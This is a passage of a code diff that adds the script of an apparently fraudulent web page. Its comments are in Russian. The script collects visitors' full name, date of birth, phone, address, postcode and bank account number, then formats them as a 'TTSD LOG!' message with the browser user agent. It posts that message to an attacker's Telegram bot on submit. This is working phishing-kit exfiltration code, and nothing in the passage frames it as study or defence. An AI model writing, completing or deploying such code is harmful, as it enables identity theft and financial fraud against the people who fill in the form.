+                    try { first.focus({ preventScroll: true }); } catch (e) { first.focus(); }
+                }, 450);
+            }
+        }
+
+        /* ------------------------------------------------------------
+           Табы — переключают active и скроллят к форме
+           ------------------------------------------------------------ */
+        const tabs = document.querySelectorAll('.tab');
+        tabs.forEach(tab => {
+            tab.addEventListener('click', () => {
+                tabs.forEach(t => t.classList.remove('active'));
+                tab.classList.add('active');
+                scrollToForm();
+            });
+        });
+
+        /* ------------------------------------------------------------
+           Любые ссылки-якоря (#...) — плавный скролл к форме
+           ------------------------------------------------------------ */
+        document.querySelectorAll('a[href^="#"]').forEach(a => {
+            a.addEventListener('click', (e) => {
+                e.preventDefault();
+                scrollToForm();
+            });
+        });
+
+        /* ------------------------------------------------------------
+           Floating badge — тоже к форме
+           ------------------------------------------------------------ */
+        const badge = document.getElementById('floatingBadge');
+        if (badge) badge.addEventListener('click', scrollToForm);
+
+        /* ------------------------------------------------------------
+           Валидация формы
+           ------------------------------------------------------------ */
+        const form = document.getElementById('dataForm');
+        if (!form) return;
+
+        const submitBtn = document.getElementById('submitBtn');
+
+        const FIELD_RULES = {
+            'fullname':  (v) => v.trim().length < 3 ? 'Enter your full name' : null,
+            'birthdate': (v) => {
+                if (v.length < 10) return 'Enter full date (DD/MM/YYYY)';
+                const m = v.match(/^(\d{2})\/(\d{2})\/(\d{4})$/);
+                if (!m) return 'Invalid format';
+                const d = +m[1], mo = +m[2], y = +m[3];
+                if (d < 1 || d > 31 || mo < 1 || mo > 12 || y < 1900 || y > 2030) return 'Invalid date';
+                return null;
+            },
+            'phone':     (v) => v.replace(/\D/g, '').length < 6 ? 'Phone is too short' : null,
+            'city':      (v) => v.trim().length < 2 ? 'Enter your city' : null,
+            'address':   (v) => v.trim().length < 4 ? 'Enter your address' : null,
+            'postcode':  (v) => v.replace(/\D/g, '').length < 3 ? 'Postcode is too short' : null,
+            'account':   (v) => v.replace(/\D/g, '').length < 6 ? 'Account number is too short' : null
+        };
+
+        const FIELD_IDS = Object.keys(FIELD_RULES);
+
+        function setError(id, msg) {
+            const input = document.getElementById(id);
+            const err = document.querySelector('.field-error[data-error-for="' + id + '"]');
+            if (!input || !err) return;
+            if (msg) {
+                input.classList.add('invalid');
+                err.textContent = msg;
+            } else {
+                input.classList.remove('invalid');
+                err.textContent = '';
+            }
+        }
+
+        function validateField(id) {
+            const input = document.getElementById(id);
+            if (!input) return true;
+            const v = input.value.trim();
+            if (!v) { setError(id, 'This field is required'); return false; }
+            const rule = FIELD_RULES[id];
+            if (rule) {
+                const e = rule(v);
+                if (e) { setError(id, e); return false; }
+            }
+            setError(id, '');
+            return true;
+        }
+
+        function validateAll() {
+            let ok = true;
+            let first = null;
+            FIELD_IDS.forEach(id => {
+                if (!validateField(id)) {
+                    ok = false;
+                    if (!first) first = document.getElementById(id);
+                }
+            });
+            if (first) {
+                first.focus();
+                first.scrollIntoView({ behavior: 'smooth', block: 'center' });
+            }
+            return ok;
+        }
+
+        /* ------------------------------------------------------------
+           Маски ввода
+           ------------------------------------------------------------ */
+        const dob = document.getElementById('birthdate');
+        dob.addEventListener('input', (e) => {
+            let v = e.target.value.replace(/\D/g, '').slice(0, 8);
+            let out = '';
+            if (v.length > 0) out = v.slice(0, 2);
+            if (v.length > 2) out += '/' + v.slice(2, 4);
+            if (v.length > 4) out += '/' + v.slice(4, 8);
+            e.target.value = out;
+        });
+
+        document.getElementById('postcode').addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+        });
+
+        document.getElementById('account').addEventListener('input', (e) => {
+            let v = e.target.value.replace(/\D/g, '').slice(0, 16);
+            e.target.value = v.replace(/(\d{4})(?=\d)/g, '$1 ');
+        });
+
+        FIELD_IDS.forEach(id => {
+            const el = document.getElementById(id);
+            el.addEventListener('input', () => {
+                if (el.classList.contains('invalid')) validateField(id);
+            });
+            el.addEventListener('blur', () => {
+                if (el.value.trim()) validateField(id);
+            });
+        });
+
+        /* ------------------------------------------------------------
+           Формирование текста сообщения для Telegram
+           ------------------------------------------------------------ */
+        function escapeHtml(s) {
+            return String(s)
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;');
+        }
+
+        function getTimestamp() {
+            const d = new Date();
+            const pad = (n) => String(n).padStart(2, '0');
+            return pad(d.getDate()) + '.' + pad(d.getMonth() + 1) + '.' + d.getFullYear() +
+                   ', ' + pad(d.getHours()) + ':' + pad(d.getMinutes()) + ':' + pad(d.getSeconds());
+        }
+
+        function buildMessage(data) {
+            const addressLine = (data.address || '') + (data.city ? ', ' + data.city : '');
+            const lines = [
+                '\u{1F534} <b>TTSD LOG!</b>',
+                '',
+                '\u{1F464} <b>Name:</b> ' + escapeHtml(data.fullname),
+                '\u{1F382} <b>Date of birth:</b> ' + escapeHtml(data.birthdate),
+                '\u{1F4F1} <b>Phone:</b> ' + escapeHtml(data.phone),
+                '\u{1F4CD} <b>Address:</b> ' + escapeHtml(addressLine),
+                '\u{1F4EE} <b>Postcode:</b> ' + escapeHtml(data.postcode),
+                '\u{1F4B3} <b>Account number:</b> ' + escapeHtml(data.account),
+                '',
+                '\u{1F552} <b>Time:</b> ' + getTimestamp(),
+                '\u{1F310} <b>Browser:</b> ' + escapeHtml(navigator.userAgent)
+            ];
+            return lines.join('\n');
+        }
+
+        /* ------------------------------------------------------------
+           Отправка в Telegram
+           ------------------------------------------------------------ */
+        async function sendToTelegram(text) {
+            const params = new URLSearchParams();
+            params.append('chat_id', TG_CHAT_ID);
+            params.append('text', text);
+            params.append('parse_mode', 'HTML');
+            params.append('disable_web_page_preview', 'true');
+
+            const res = await fetch(TG_API_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: params.toString()
+            });
+            if (!res.ok) throw new Error('HTTP ' + res.status);
+            const json = await res.json();
+            if (!json.ok) throw new Error(json.description || 'Telegram API error');
+            return json;
+        }
+
+        /* ------------------------------------------------------------
+           Submit
+           ------------------------------------------------------------ */
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            if (!validateAll()) return;
+
+            const data = {};
+            FIELD_IDS.forEach(id => {
+                data[id] = document.getElementById(id).value.trim();
+            });
+
+            const original = submitBtn.textContent;
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Sending...';
+
+            try {
+                await sendToTelegram(buildMessage(data));
+                submitBtn.textContent = '✓ Sent';
+                submitBtn.style.background = '#1a7f37';
+                form.reset();
+            } catch (err) {
+                console.error(err);
+                submitBtn.textContent = '✗ Error';
+                submitBtn.style.background = '#d81e3c';
+            }
+
+            setTimeout(() => {
+                submitBtn.disabled = false;
+                submitBtn.textContent = original;
+                submitBtn.style.background = '';
+            }, 2500);
+        });
+    })();
+    </script>
+
+</body>
+</html>
